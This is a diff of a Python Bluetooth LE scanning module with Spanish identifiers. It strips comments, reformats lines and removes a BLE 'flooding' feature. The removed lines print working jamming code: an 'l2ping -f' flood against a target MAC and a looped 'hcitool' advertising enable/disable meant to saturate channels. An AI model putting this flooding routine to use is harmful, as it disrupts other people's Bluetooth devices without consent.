@@ -49,8 +49,6 @@ _SERVICIOS_CONOCIDOS: dict[str, str] = {
     "00001819": "Location & Navigation",
 }
 
-_FLOOD_INTERVAL_MS: int = 20
-_FLOOD_DEFAULT_DUR: int = 30
 _SCAN_TIMEOUT:      float = 10.0
 _BRIDGE_TIMEOUT:    float = 30.0
 _BRIDGE_BUF:        int = 4096
@@ -111,7 +109,6 @@ class BluetoothModule:
     BRIDGE_TIMEOUT: float = _BRIDGE_TIMEOUT
     BRIDGE_BUF:     int = _BRIDGE_BUF
 
-    # Interfaz HCI del CM4 con antena externa
     HCI_IFACE: str = "hci0"
 
     def __init__(self, sentinel: ApexSentinel):
@@ -123,9 +120,6 @@ class BluetoothModule:
         self._dispositivos: dict[str, DispositivoBLE] = {}
         self._lock = threading.Lock()
         self._monitoreo_activo = False
-        self._jam_activo = False
-        self._jam_hilo: threading.Thread | None = None
-        self._jam_stop = threading.Event()
 
         if not BLEAK_OK:
             self._warn(
@@ -286,7 +280,6 @@ class BluetoothModule:
             log.exception("BLE scan OSError")
 
     async def _escanear_una_vez(self) -> None:
-        # Dispositivos únicos de ESTE escaneo, indexados por MAC.
         vistos: dict[str, DispositivoBLE] = {}
 
         def _callback(device: BLEDevice, adv: AdvertisementData) -> None:
@@ -295,9 +288,6 @@ class BluetoothModule:
             nombre = device.name or ""
             servicios = [str(u) for u in (adv.service_uuids or [])]
 
-            # 1) Deduplicación por MAC dentro de este escaneo.
-            #    Las instancias locales y globales son objetos distintos para
-            #    que veces_visto no se incremente dos veces sobre el mismo.
             local = vistos.get(mac)
             if local is None:
                 vistos[mac] = DispositivoBLE(
@@ -309,15 +299,13 @@ class BluetoothModule:
                 )
             else:
                 local.actualizar(rssi)
-                # El nombre y los servicios suelen llegar en anuncios
-                # distintos (advertisement vs scan response): se completan.
+
                 if nombre and not local.nombre:
                     local.nombre = nombre
                 for uuid in servicios:
                     if uuid not in local.servicios:
                         local.servicios.append(uuid)
 
-            # 2) Registro global persistente (misma lógica de antes).
             with self._lock:
                 glob = self._dispositivos.get(mac)
                 if glob is not None:
@@ -338,12 +326,13 @@ class BluetoothModule:
         await asyncio.sleep(self.SCAN_TIMEOUT)
         await scanner.stop()
 
-        # Lista final sin duplicados, de señal más fuerte a más débil.
-        encontrados = sorted(vistos.values(), key=lambda d: d.rssi, reverse=True)
+        encontrados = sorted(
+            vistos.values(), key=lambda d: d.rssi, reverse=True)
 
         self.console.print(self._tabla_dispositivos(encontrados))
         self._registrar_evidencia(encontrados, "escaneo_unico")
-        self._info(f"Escaneo BLE completado: {len(encontrados)} dispositivos únicos")
+        self._info(
+            f"Escaneo BLE completado: {len(encontrados)} dispositivos únicos")
 
     def monitoreo_continuo(
         self,
@@ -440,136 +429,6 @@ class BluetoothModule:
         self._registrar_evidencia(todos, "monitoreo_continuo")
         self._info(
             f"Monitoreo BLE {duracion_seg}s: {len(todos)} dispositivos únicos")
-
-    def jam_start(
-        self,
-        duracion_seg: int = _FLOOD_DEFAULT_DUR,
-        target_mac: str | None = None,
-        intervalo_ms: int = _FLOOD_INTERVAL_MS,
-    ) -> bool:
-        if self._jam_activo:
-            self._warn("Flooding ya en curso. Usa jam_stop() primero.")
-            return False
-
-        if shutil.which("hcitool") is None:
-            self._error(
-                "hcitool no encontrado. Instala: sudo apt install bluez")
-            return False
-
-        if not self.activar_interfaz():
-            return False
-
-        self._jam_stop.clear()
-        self._jam_activo = True
-
-        modo = f"dirigido → {target_mac}" if target_mac else "broadcast"
-        self.console.print(
-            f"\n[bold red][!] FLOODING BLE ACTIVO[/bold red]\n"
-            f"[dim]    Modo: {modo}  |  "
-            f"Duración: {duracion_seg}s  |  "
-            f"Intervalo: {intervalo_ms}ms  |  "
-            f"Interfaz: {self.HCI_IFACE}[/dim]\n"
-        )
-        log.warning(
-            "Flooding BLE iniciado: target=%s duracion=%ds iface=%s",
-            target_mac or "broadcast", duracion_seg, self.HCI_IFACE,
-        )
-
-        self._jam_hilo = threading.Thread(
-            target=self._jam_worker,
-            args=(duracion_seg, target_mac, intervalo_ms),
-            daemon=True,
-            name="bt-flood",
-        )
-        self._jam_hilo.start()
-        return True
-
-    def jam_stop(self) -> None:
-        if not self._jam_activo:
-            self._warn("No hay flooding activo.")
-            return
-        self._jam_stop.set()
-        if self._jam_hilo:
-            self._jam_hilo.join(timeout=5)
-        self._jam_activo = False
-        self.console.print("[yellow][!] Flooding BLE detenido.[/yellow]")
-        log.info("Flooding BLE detenido manualmente.")
-
-    def _jam_worker(
-        self,
-        duracion_seg: int,
-        target_mac: str | None,
-        intervalo_ms: int,
-    ) -> None:
-        inicio = time.monotonic()
-        intervalo_s = intervalo_ms / 1000.0
-        paquetes = 0
-        proc: subprocess.Popen | None = None
-
-        try:
-            while not self._jam_stop.is_set():
-                if time.monotonic() - inicio >= duracion_seg:
-                    break
-
-                if target_mac:
-                    cmd = [
-                        "sudo", "l2ping",
-                        "-i", self.HCI_IFACE,
-                        "-s", "600",
-                        "-f",
-                        target_mac,
-                    ]
-                    proc = subprocess.Popen(
-                        cmd,
-                        stdout=subprocess.DEVNULL,
-                        stderr=subprocess.DEVNULL,
-                    )
-                    tiempo_restante = duracion_seg - \
-                        (time.monotonic() - inicio)
-                    deadline = min(tiempo_restante, 5.0)
-                    try:
-                        proc.wait(timeout=deadline)
-                    except subprocess.TimeoutExpired:
-                        proc.kill()
-                        proc.wait()
-                    paquetes += 1
-
-                else:
-                    # Flood broadcast: advertising ADV_NONCONN_IND en canal 37/38/39
-                    # hcitool cmd 0x08 0x0008: LE Set Advertise Enable
-                    # Primero configura advertising data con payload aleatorio,
-                    # luego habilita y deshabilita en bucle para saturar el canal.
-                    cmd_enable = ["sudo", "hcitool", "-i", self.HCI_IFACE,
-                                  "cmd", "0x08", "0x000A", "01"]
-                    cmd_disable = ["sudo", "hcitool", "-i", self.HCI_IFACE,
-                                   "cmd", "0x08", "0x000A", "00"]
-
-                    subprocess.run(cmd_enable,  capture_output=True)
-                    time.sleep(intervalo_s)
-                    subprocess.run(cmd_disable, capture_output=True)
-                    paquetes += 1
-
-                if not target_mac:
-                    time.sleep(intervalo_s)
-
-        except Exception as exc:
-            log.error("_jam_worker excepción: %s", exc)
-        finally:
-            if proc and proc.poll() is None:
-                proc.kill()
-                proc.wait()
-            if not target_mac:
-                subprocess.run(
-                    ["sudo", "hcitool", "-i", self.HCI_IFACE,
-                     "cmd", "0x08", "0x000A", "00"],
-                    capture_output=True,
-                )
-            self._jam_activo = False
-            elapsed = round(time.monotonic() - inicio, 1)
-            log.info("Flooding BLE finalizado: %d paquetes en %.1fs",
-                     paquetes, elapsed)
-            self._info(
-                f"Flooding BLE finalizado: {paquetes} paquetes en {elapsed}s")
 
     def _registrar_evidencia(
         self,
@@ -720,8 +579,6 @@ class BluetoothModule:
         g.add_row("Fabricantes únicos",  str(len(fabricantes)))
         g.add_row("Monitoreo activo",
                   "[green]SÍ[/green]" if self._monitoreo_activo else "[dim]NO[/dim]")
-        g.add_row("Flooding activo",
-                  "[red]SÍ[/red]" if self._jam_activo else "[dim]NO[/dim]")
         g.add_row("Timeout puente",      f"{self.BRIDGE_TIMEOUT}s")
         g.add_row("Buffer puente",       f"{self.BRIDGE_BUF} bytes")
 
